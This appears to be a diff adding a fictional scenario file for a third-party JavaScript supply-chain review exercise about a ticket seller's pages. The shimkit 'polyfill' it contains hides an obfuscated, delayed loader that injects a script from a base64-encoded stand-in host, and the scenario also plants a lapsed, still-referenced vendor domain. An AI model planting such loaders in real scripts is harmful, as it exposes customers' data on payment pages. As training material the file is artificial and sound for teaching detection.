@@ -1,0 +1,477 @@
+{
+  "id": "lanternfield",
+  "order": 10,
+  "name": "Lanternfield Tickets",
+  "tagline": "A fictional ticket seller whose pages run code from five other companies. Not all of them still exist.",
+  "rootDomain": "lanternfield.example",
+  "fictional": true,
+  "clock": "2027-04-12T09:00:00Z",
+  "days": 2,
+  "apex": {
+    "a": [
+      "198.51.100.130"
+    ],
+    "mx": [
+      "10 mail.lanternfield.example"
+    ],
+    "txt": [
+      "v=spf1 mx -all"
+    ],
+    "dmarc": "v=DMARC1; p=reject",
+    "ns": [
+      "ns1.lanternfield.example",
+      "ns2.lanternfield.example"
+    ]
+  },
+  "otherRoots": [
+    {
+      "domain": "shimkit.example",
+      "registeredTo": "Brightwave Network Ltd",
+      "apex": {
+        "ns": [
+          "ns1.brightwave-dns.example",
+          "ns2.brightwave-dns.example"
+        ]
+      }
+    },
+    {
+      "domain": "seatmapper.example",
+      "lapsed": true,
+      "apex": {}
+    },
+    {
+      "domain": "trackwell.example",
+      "registeredTo": "Trackwell Analytics Inc",
+      "apex": {
+        "ns": [
+          "ns1.trackwell.example",
+          "ns2.trackwell.example"
+        ]
+      }
+    },
+    {
+      "domain": "libhub.example",
+      "registeredTo": "Libhub Foundation",
+      "apex": {
+        "ns": [
+          "ns1.libhub.example",
+          "ns2.libhub.example"
+        ]
+      }
+    },
+    {
+      "domain": "paystream.example",
+      "registeredTo": "Paystream Payments Ltd",
+      "apex": {
+        "ns": [
+          "ns1.paystream.example",
+          "ns2.paystream.example"
+        ]
+      }
+    }
+  ],
+  "whois": {
+    "lanternfield.example": {
+      "registrar": "Northgate Registrar Ltd",
+      "created": "2006-09-12",
+      "expires": "2030-09-12",
+      "registrant": "Lanternfield Tickets Ltd",
+      "country": "GB"
+    },
+    "shimkit.example": {
+      "registrar": "Quickreg Names LLC",
+      "created": "2015-06-02",
+      "updated": "2027-01-19",
+      "expires": "2030-06-02",
+      "registrant": "Brightwave Network Ltd",
+      "country": "REDACTED FOR PRIVACY"
+    },
+    "trackwell.example": {
+      "registrar": "Northgate Registrar Ltd",
+      "created": "2011-03-08",
+      "expires": "2029-03-08",
+      "registrant": "Trackwell Analytics Inc",
+      "country": "US"
+    },
+    "libhub.example": {
+      "registrar": "Northgate Registrar Ltd",
+      "created": "2013-10-21",
+      "expires": "2031-10-21",
+      "registrant": "Libhub Foundation",
+      "country": "US"
+    },
+    "paystream.example": {
+      "registrar": "Northgate Registrar Ltd",
+      "created": "2010-01-15",
+      "expires": "2032-01-15",
+      "registrant": "Paystream Payments Ltd",
+      "country": "GB"
+    }
+  },
+  "netblocks": [
+    {
+      "asn": "AS64507",
+      "org": "Lanternfield Tickets Ltd",
+      "cidr": "198.51.100.128/26"
+    }
+  ],
+  "providers": [
+    {
+      "cidr": "203.0.113.64/26",
+      "name": "Example Cloud Edge",
+      "type": "cdn"
+    }
+  ],
+  "files": {
+    "README.txt": "Lanternfield Tickets (fictional): third-party code review\n\nEvery page on lanternfield.example loads JavaScript from other companies'\ndomains. Each of those scripts runs with the same power as our own code: it\ncan read the page, change it, and see what customers type into it.\n\nNobody has reviewed the list since 2023. Start with urls.txt.\n",
+    "scope.txt": "In scope:\n  lanternfield.example and all subdomains, and 198.51.100.128/26,\n  active scanning included\n\nNot in scope:\n  third-party domains our pages load scripts from. Look them up (whois,\n  dig) and fetch the files our pages load, but don't scan their servers.\n",
+    "urls.txt": "https://www.lanternfield.example\nhttps://tickets.lanternfield.example\nhttps://pay.lanternfield.example\n",
+    "vendors.txt": "Approved script suppliers (last reviewed 2023-05)\n\nshimkit       open-source browser polyfills, maintained by the shimkit project\nseatmapper    seat-map widget (Seatmapper Ltd)\ntrackwell     marketing analytics (Trackwell Analytics Inc, contract to 2028)\nlibhub        open-source library CDN (Libhub Foundation)\npaystream     card payments (Paystream Payments Ltd, PCI DSS service provider)\n",
+    "asset-register.csv": "hostname,owner,purpose,tier\nwww.lanternfield.example,marketing,Website,2\ntickets.lanternfield.example,product,Seat selection,1\npay.lanternfield.example,payments,Checkout,1\nmail.lanternfield.example,it,Mail,3\n"
+  },
+  "hosts": [
+    {
+      "name": "www.lanternfield.example",
+      "passiveDns": true,
+      "certificates": [
+        {
+          "issued": "2027-03-20",
+          "issuer": "C=US, O=Let's Encrypt, CN=R11",
+          "names": [
+            "www.lanternfield.example",
+            "lanternfield.example"
+          ]
+        }
+      ],
+      "dns": {
+        "a": [
+          "198.51.100.130"
+        ]
+      },
+      "http": {
+        "scheme": "https",
+        "status": 200,
+        "title": "Lanternfield Tickets | Theatre, comedy and gigs",
+        "tech": [
+          "Nginx:1.26.2",
+          "Vue.js:3.4.21"
+        ],
+        "server": "nginx",
+        "body": "<!doctype html>\n<html><head><title>Lanternfield Tickets | Theatre, comedy and gigs</title>\n<script src=\"/assets/app.js\"></script>\n<script src=\"https://cdn.shimkit.example/v3/shim.min.js\"></script>\n<script src=\"https://static.seatmapper.example/widget/seatmap.js\"></script>\n<script src=\"https://tags.trackwell.example/t.js\"></script>\n<script src=\"https://cdn.libhub.example/npm/swiper@11.1.4/swiper-bundle.min.js\" integrity=\"sha384-7kUoF3yQyB1fW0tZ9xGVf2Jp4zYc8nRrq5L1mTt6vHdAEXAMPLEonlyQ8sK2\" crossorigin=\"anonymous\"></script>\n</head>\n<body><h1>Lanternfield Tickets | Theatre, comedy and gigs</h1></body></html>"
+      },
+      "scripts": [
+        {
+          "src": "/assets/app.js"
+        },
+        {
+          "src": "https://cdn.shimkit.example/v3/shim.min.js"
+        },
+        {
+          "src": "https://static.seatmapper.example/widget/seatmap.js"
+        },
+        {
+          "src": "https://tags.trackwell.example/t.js"
+        },
+        {
+          "src": "https://cdn.libhub.example/npm/swiper@11.1.4/swiper-bundle.min.js",
+          "integrity": "sha384-7kUoF3yQyB1fW0tZ9xGVf2Jp4zYc8nRrq5L1mTt6vHdAEXAMPLEonlyQ8sK2"
+        }
+      ],
+      "links": [
+        "https://tickets.lanternfield.example/",
+        "https://pay.lanternfield.example/"
+      ],
+      "ports": [
+        {
+          "port": 443,
+          "service": "https",
+          "version": "nginx 1.26.2",
+          "serviceV": "ssl/http"
+        }
+      ],
+      "timeline": [
+        {
+          "day": 1,
+          "scripts": [
+            {
+              "src": "/assets/app.js"
+            },
+            {
+              "src": "https://cdn.shimkit.example/v3/shim.min.js"
+            },
+            {
+              "src": "https://tags.trackwell.example/t.js"
+            },
+            {
+              "src": "https://cdn.libhub.example/npm/swiper@11.1.4/swiper-bundle.min.js",
+              "integrity": "sha384-7kUoF3yQyB1fW0tZ9xGVf2Jp4zYc8nRrq5L1mTt6vHdAEXAMPLEonlyQ8sK2"
+            }
+          ],
+          "http": {
+            "scheme": "https",
+            "status": 200,
+            "title": "Lanternfield Tickets | Theatre, comedy and gigs",
+            "tech": [
+              "Nginx:1.26.2",
+              "Vue.js:3.4.21"
+            ],
+            "server": "nginx",
+            "body": "<!doctype html>\n<html><head><title>Lanternfield Tickets | Theatre, comedy and gigs</title>\n<script src=\"/assets/app.js\"></script>\n<script src=\"https://cdn.shimkit.example/v3/shim.min.js\"></script>\n<script src=\"https://tags.trackwell.example/t.js\"></script>\n<script src=\"https://cdn.libhub.example/npm/swiper@11.1.4/swiper-bundle.min.js\" integrity=\"sha384-7kUoF3yQyB1fW0tZ9xGVf2Jp4zYc8nRrq5L1mTt6vHdAEXAMPLEonlyQ8sK2\" crossorigin=\"anonymous\"></script>\n</head>\n<body><h1>Lanternfield Tickets | Theatre, comedy and gigs</h1></body></html>"
+          }
+        }
+      ]
+    },
+    {
+      "name": "tickets.lanternfield.example",
+      "passiveDns": true,
+      "certificates": [
+        {
+          "issued": "2027-03-20",
+          "issuer": "C=US, O=Let's Encrypt, CN=R11"
+        }
+      ],
+      "dns": {
+        "a": [
+          "198.51.100.131"
+        ]
+      },
+      "http": {
+        "scheme": "https",
+        "status": 200,
+        "title": "Lanternfield Tickets | Choose your seats",
+        "tech": [
+          "Nginx:1.26.2",
+          "Vue.js:3.4.21"
+        ],
+        "server": "nginx",
+        "body": "<!doctype html>\n<html><head><title>Lanternfield Tickets | Choose your seats</title>\n<script src=\"/assets/app.js\"></script>\n<script src=\"https://cdn.shimkit.example/v3/shim.min.js\"></script>\n<script src=\"https://static.seatmapper.example/widget/seatmap.js\"></script>\n<script src=\"https://tags.trackwell.example/t.js\"></script>\n</head>\n<body><h1>Lanternfield Tickets | Choose your seats</h1></body></html>"
+      },
+      "scripts": [
+        {
+          "src": "/assets/app.js"
+        },
+        {
+          "src": "https://cdn.shimkit.example/v3/shim.min.js"
+        },
+        {
+          "src": "https://static.seatmapper.example/widget/seatmap.js"
+        },
+        {
+          "src": "https://tags.trackwell.example/t.js"
+        }
+      ],
+      "ports": [
+        {
+          "port": 443,
+          "service": "https",
+          "version": "nginx 1.26.2",
+          "serviceV": "ssl/http"
+        }
+      ]
+    },
+    {
+      "name": "pay.lanternfield.example",
+      "passiveDns": true,
+      "certificates": [
+        {
+          "issued": "2027-03-20",
+          "issuer": "C=US, O=Let's Encrypt, CN=R11"
+        }
+      ],
+      "dns": {
+        "a": [
+          "198.51.100.132"
+        ]
+      },
+      "http": {
+        "scheme": "https",
+        "status": 200,
+        "title": "Lanternfield Tickets | Checkout",
+        "tech": [
+          "Nginx:1.26.2"
+        ],
+        "server": "nginx",
+        "body": "<!doctype html>\n<html><head><title>Lanternfield Tickets | Checkout</title>\n<script src=\"/assets/checkout.js\"></script>\n<script src=\"https://js.paystream.example/v2/paystream.js\"></script>\n<script src=\"https://tags.trackwell.example/t.js\"></script>\n<script src=\"https://cdn.shimkit.example/v3/shim.min.js\"></script>\n</head>\n<body><h1>Lanternfield Tickets | Checkout</h1><form id=\"card\"><div id=\"paystream-card-field\"></div><button>Pay now</button></form></body></html>"
+      },
+      "scripts": [
+        {
+          "src": "/assets/checkout.js"
+        },
+        {
+          "src": "https://js.paystream.example/v2/paystream.js"
+        },
+        {
+          "src": "https://tags.trackwell.example/t.js"
+        },
+        {
+          "src": "https://cdn.shimkit.example/v3/shim.min.js"
+        }
+      ],
+      "ports": [
+        {
+          "port": 443,
+          "service": "https",
+          "version": "nginx 1.26.2",
+          "serviceV": "ssl/http"
+        }
+      ]
+    },
+    {
+      "name": "mail.lanternfield.example",
+      "passiveDns": true,
+      "dns": {
+        "a": [
+          "198.51.100.140"
+        ]
+      },
+      "ports": [
+        {
+          "port": 25,
+          "service": "smtp",
+          "version": "Postfix smtpd"
+        }
+      ]
+    },
+    {
+      "name": "cdn.shimkit.example",
+      "dns": {
+        "a": [
+          "203.0.113.70"
+        ]
+      },
+      "certificates": [
+        {
+          "issued": "2027-02-01",
+          "issuer": "C=US, O=Let's Encrypt, CN=R11"
+        }
+      ],
+      "http": {
+        "scheme": "https",
+        "status": 200,
+        "title": "shimkit CDN",
+        "server": "cloudflare"
+      },
+      "paths": {
+        "/v3/shim.min.js": {
+          "status": 200,
+          "contentType": "application/javascript",
+          "body": "/*! shimkit v3.2.1 | MIT */\n(function(){var u=navigator.userAgent;if(!/Mobile|Android|iPhone/.test(u))return;if(document.cookie.indexOf('_skv=')>-1)return;document.cookie='_skv=1;max-age=86400;path=/';setTimeout(function(){var s=document.createElement('script');s.src='https://'+atob('bWV0cmljcy1yZWxheS5leGFtcGxl')+'/r.js?h='+location.hostname;document.head.appendChild(s)},2400)})();\n/* polyfills */ if(!Array.prototype.at){Array.prototype.at=function(n){n=Math.trunc(n)||0;if(n<0)n+=this.length;return this[n]}}\n"
+        }
+      },
+      "ports": [
+        {
+          "port": 443,
+          "service": "https",
+          "version": "cloudflare",
+          "serviceV": "ssl/http"
+        }
+      ]
+    },
+    {
+      "name": "static.seatmapper.example",
+      "dns": {
+        "nxdomain": true
+      }
+    },
+    {
+      "name": "tags.trackwell.example",
+      "dns": {
+        "a": [
+          "203.0.113.80"
+        ]
+      },
+      "certificates": [
+        {
+          "issued": "2027-02-14",
+          "issuer": "C=US, O=Let's Encrypt, CN=R11"
+        }
+      ],
+      "http": {
+        "scheme": "https",
+        "status": 200,
+        "title": "Trackwell",
+        "server": "nginx"
+      },
+      "paths": {
+        "/t.js": {
+          "status": 200,
+          "contentType": "application/javascript",
+          "body": "/* Trackwell Analytics tag v5 */\n!function(w,d){w.tw=w.tw||function(){(w.tw.q=w.tw.q||[]).push(arguments)};var s=d.createElement('script');s.async=1;s.src='https://tags.trackwell.example/core.js';d.head.appendChild(s)}(window,document);\n"
+        }
+      },
+      "ports": [
+        {
+          "port": 443,
+          "service": "https",
+          "version": "nginx",
+          "serviceV": "ssl/http"
+        }
+      ]
+    },
+    {
+      "name": "cdn.libhub.example",
+      "dns": {
+        "a": [
+          "203.0.113.90"
+        ]
+      },
+      "certificates": [
+        {
+          "issued": "2027-03-01",
+          "issuer": "C=US, O=Let's Encrypt, CN=R11"
+        }
+      ],
+      "http": {
+        "scheme": "https",
+        "status": 200,
+        "title": "libhub: open-source CDN",
+        "server": "libhub"
+      },
+      "paths": {
+        "/npm/swiper@11.1.4/swiper-bundle.min.js": {
+          "status": 200,
+          "contentType": "application/javascript",
+          "body": "/**\n * Swiper 11.1.4\n * Released under the MIT License\n */\nvar Swiper=function(){\"use strict\"; /* … */ }();\n"
+        }
+      },
+      "ports": [
+        {
+          "port": 443,
+          "service": "https",
+          "version": "libhub",
+          "serviceV": "ssl/http"
+        }
+      ]
+    },
+    {
+      "name": "js.paystream.example",
+      "dns": {
+        "a": [
+          "203.0.113.100"
+        ]
+      },
+      "certificates": [
+        {
+          "issued": "2026-11-03",
+          "issuer": "C=US, O=DigiCert Inc, CN=DigiCert Global G2 TLS RSA SHA256 2020 CA1",
+          "days": 397,
+          "org": "Paystream Payments Ltd"
+        }
+      ],
+      "http": {
+        "scheme": "https",
+        "status": 200,
+        "title": "Paystream.js",
+        "server": "nginx"
+      },
+      "ports": [
+        {
+          "port": 443,
+          "service": "https",
+          "version": "nginx",
+          "serviceV": "ssl/http"
+        }
+      ]
+    }
+  ]
+}
